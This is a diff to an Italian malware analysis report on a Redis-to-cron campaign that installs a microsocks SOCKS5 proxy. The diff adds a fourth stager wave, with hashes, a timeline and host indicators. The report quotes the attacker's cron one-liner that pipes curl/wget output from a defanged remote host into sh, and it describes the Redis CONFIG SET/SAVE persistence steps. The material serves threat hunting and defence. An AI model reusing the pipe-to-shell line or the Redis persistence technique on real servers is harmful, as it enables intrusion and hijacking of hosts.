@@ -18,6 +18,7 @@
 | **Compilatore (`.comment`)** | `GCC: (Ubuntu 11.4.0-1ubuntu1~22.04.3) 11.4.0` |
 | **Sorgente compilato (`STT_FILE`)** | `sockssrv.c` (`rofl0r/microsocks` v1.0.5+) |
 | **Stager Ondata 3** | `6e31b0b992be26ea_redis_d` (`523 B`, `#!/bin/sh`, SHA-256 `6e31b0b992be26ea1312473ebe5d1164e400f4dc077c258f084f21a7685f7ec8`) |
+| **Stager Ondata 4** | `64a1e3e32d2370e8_redis_d` (`1,006 B`, `#!/bin/sh`, SHA-256 `64a1e3e32d2370e8bbe428dd13cd5b114bc183a3456c67b5ce87b3b9515e5c0e`) |
 | **VirusTotal** | https://www.virustotal.com/gui/file/f3a9f3c62cf1fb3756996f6aa02aec4a83b31e84a11ff28987db912d527fc7a0 |
 
 ### Sezioni ELF principali (`32` sezioni totali)
@@ -46,8 +47,10 @@
 | `17:02:43.629Z` | Ondata 3 (`/d?p=23448`) | `CONFIG SET dir /etc/cron.d` → `SET a4x <cron_v3 pipe-to-shell>` → `SAVE` |
 | `17:02:49.928Z` | Ondata 3 (`/var/spool/cron`) | `CONFIG SET dir /var/spool/cron` → `SET a4x <cron_v3 pipe-to-shell>` → `SAVE` |
 | `17:02:56.221Z` | Ondata 3 (`crontabs`) | `CONFIG SET dir /var/spool/cron/crontabs` → `SET a4x <cron_v3 pipe-to-shell>` → `SAVE` |
+| `18:51:20.594Z` | Ondata 4 (`/d?p=23448` v2) | `CONFIG SET dir /etc/cron.d` → `SET a4x <cron_v3 pipe-to-shell>` → `SAVE` (serve stager `1,006 B`) |
+| `19:24:52.610Z` | Ondata 4 (replay) | Stessa sequenza su `/etc/cron.d`, `/var/spool/cron`, `/var/spool/cron/crontabs` |
 
-### Evoluzione tra Ondata 1 (`16:06Z`), Ondata 2 (`16:28Z`) e Ondata 3 (`17:02Z`)
+### Evoluzione tra Ondate 1 (`16:06Z`), 2 (`16:28Z`), 3 (`17:02Z`) e 4 (`18:51Z`)
 
 - **Ondata 1 (`pgrep` guard)**:
   ```sh
@@ -66,6 +69,7 @@
   ```
 - **Ondata 2 (file sentinella `M=/var/tmp/.a4m2.23448`)**: sostituisce `if ! pgrep -f 'a4m2 -p 23448'` con `M=/var/tmp/.a4m2.23448; if [ ! -f $M ]; then pkill -f '[.]a4m -p 23448' ...` + healthcheck `elif ! bash -c 'exec 3<>/dev/tcp/127.0.0.1/23448'`.
 - **Ondata 3 (stager dinamico `/d?p=23448`, `17:02Z`)**: riduce la riga cron a un one-liner `(curl -fsS 'hxxp://54.86.87[.]30:8899/d?p=23448' 2>/dev/null || wget -qO- ...) | sh ; sleep 1 ; echo A4OK`. La route `/d?p=23448` genera uno script `#!/bin/sh` ([`modules/04_wave3_stager.sh`](modules/04_wave3_stager.sh), `523 B`) che unifica il controllo sentinel e healthcheck (`if [ ! -f $M ] || ! bash -c 'exec 3<>/dev/tcp/127.0.0.1/23448'`) e avvia `.a4m2` con `setsid`.
+- **Ondata 4 (stager dinamico `/d?p=23448` v2, `18:51Z` / `19:24Z`)**: aggiorna lo script server-side su `/d?p=23448` ([`modules/05_wave4_stager.sh`](modules/05_wave4_stager.sh), `1,006 B`): aggiunge `export no_proxy='*' NO_PROXY='*'` e `curl --noproxy '*'`, sostituisce il lockfile/bashism con un PIDfile POSIX (`M=/tmp/.a4m2.23448.pid` + `kill -0 $(cat $M)`), verifica che il binario scaricato sia `>= 30000` byte con fallback su `/var/tmp/.a4m2`, e nel ciclo sulle 5 directory attende `sleep 0.4` salvando `$PID > $M` solo se `kill -0 $PID` ha successo (escludendo le copie terminate per `EADDRINUSE`).
 - **Analisi operativa del dropper**:
   - **Bug `pgrep -f` nell'Ondata 1 (riprodotto in laboratorio)**: `cron` esegue il job tramite `sh -c "<riga>"`, che contiene già la stringa `a4m2 -p 23448`. Riprodotto con `sh -c "pgrep -f 'prova -p 1' && echo TROVATO; sleep 0 # prova -p 1"`: `pgrep -f` matcha la shell stessa (`TROVATO`), rendendo `! pgrep` sempre falso e bloccando il download. Questo spiega il passaggio (22 minuti dopo) al file sentinella `/var/tmp/.a4m2.23448` e l'uso delle parentesi quadre `[.]a4m` per evitare il self-match.
   - **Iterazione precedente (`.a4m`)**: `pkill -f 'a4m -p 23448'` / `'[.]a4m -p 23448'` mira a sostituire una versione anteriore della stessa campagna (utile come pivot di threat hunting).
@@ -122,9 +126,10 @@ Il binario non è strippato: tutte le 22 funzioni/simboli applicativi occupano s
 | URL / Porta | `hxxp://54.86.87[.]30:8899/microsocks`, `hxxp://54.86.87[.]30:8899/d?p=23448` (`8899/tcp`) | Distribuzione binario `microsocks` e stager dinamico Ondata 3 |
 | HTTP Banner | `Server: a4 Python/3.10.12` (body `/` = `a4`) | Server staging custom su `:8899` |
 | SHA-256 (ELF) | `f3a9f3c62cf1fb3756996f6aa02aec4a83b31e84a11ff28987db912d527fc7a0` | Binario ELF x86-64 statico (`microsocks`) |
-| SHA-256 (Script) | `6e31b0b992be26ea1312473ebe5d1164e400f4dc077c258f084f21a7685f7ec8` | Stager shell Ondata 3 (`/d?p=23448`, `523 B`) |
+| SHA-256 (Script v3) | `6e31b0b992be26ea1312473ebe5d1164e400f4dc077c258f084f21a7685f7ec8` | Stager shell Ondata 3 (`/d?p=23448`, `523 B`) |
+| SHA-256 (Script v4) | `64a1e3e32d2370e8bbe428dd13cd5b114bc183a3456c67b5ce87b3b9515e5c0e` | Stager shell Ondata 4 (`/d?p=23448`, `1,006 B`) |
 | Redis Key | `a4x` | Chiave usata per scrivere i payload cron via `SET a4x` |
-| Artefatti host | `/etc/cron.d/a4hunt`, `/var/tmp/.a4m2`, `/var/tmp/.a4m2.23448`, `.a4m` (v1), `23448/tcp` | Persistenza cron, sentinel/dropper e proxy SOCKS5 |
+| Artefatti host | `/etc/cron.d/a4hunt`, `/var/tmp/.a4m2`, `/var/tmp/.a4m2.23448`, `/tmp/.a4m2.23448.pid`, `.a4m` (v1), `23448/tcp` | Persistenza cron, sentinel/PIDfile e proxy SOCKS5 |
 
 ### MITRE ATT&CK
 - **`T1190`** (Exploit Public-Facing Application) — Redis esposto senza autenticazione.
